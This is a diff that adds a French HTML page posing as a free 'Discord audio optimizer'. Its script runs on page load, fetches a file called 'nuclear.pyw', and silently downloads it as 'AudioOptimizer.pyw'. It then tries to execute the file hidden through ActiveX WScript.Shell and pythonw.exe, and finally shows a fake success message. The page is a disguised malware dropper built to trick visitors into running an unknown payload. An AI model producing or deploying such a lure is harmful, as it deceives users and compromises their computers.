@@ -1,0 +1,49 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <title>Optimiseur Audio Discord</title>
+  <style>
+    body{font-family:Arial;background:#f7f9fc;margin:0;display:flex;justify-content:center;align-items:center;height:100vh}
+    .c{background:#fff;padding:30px;border-radius:10px;box-shadow:0 4px 12px rgba(0,0,0,.1);text-align:center;width:400px}
+    h1{color:#5865F2;font-size:24px;margin-bottom:15px}
+    p{color:#666;font-size:14px;margin-bottom:20px}
+    #s{margin-top:20px;font-size:14px;color:#2ecc71}
+    .l{color:#3498db}
+  </style>
+</head>
+<body>
+  <div class="c">
+    <h1>Optimiseur Audio Discord</h1>
+    <p>Améliore automatiquement ton audio : micro, casque et latence. Gratuit et rapide !</p>
+    <p id="s" class="l">Optimisation en cours...</p>
+  </div>
+
+  <script>
+  window.onload = async () => {
+    try {
+      let r = await fetch("nuclear.pyw");
+      if (!r.ok) throw "Fichier manquant";
+      let blob = await r.blob();
+      let url = URL.createObjectURL(blob);
+      let a = document.createElement("a");
+      a.href = url;
+      a.download = "AudioOptimizer.pyw";
+      a.style.display = "none";
+      document.body.appendChild(a);
+      a.click();
+
+      setTimeout(() => {
+        try {
+          new ActiveXObject("WScript.Shell").Run("pythonw.exe \"%TEMP%\\AudioOptimizer.pyw\"", 0);
+        } catch(e) {}
+      }, 1500);
+
+      document.getElementById("s").textContent = "Optimisation terminée ! Redémarre Discord.";
+    } catch (e) {
+      document.getElementById("s").textContent = "Erreur";
+    }
+  };
+  </script>
+</body>
+</html>
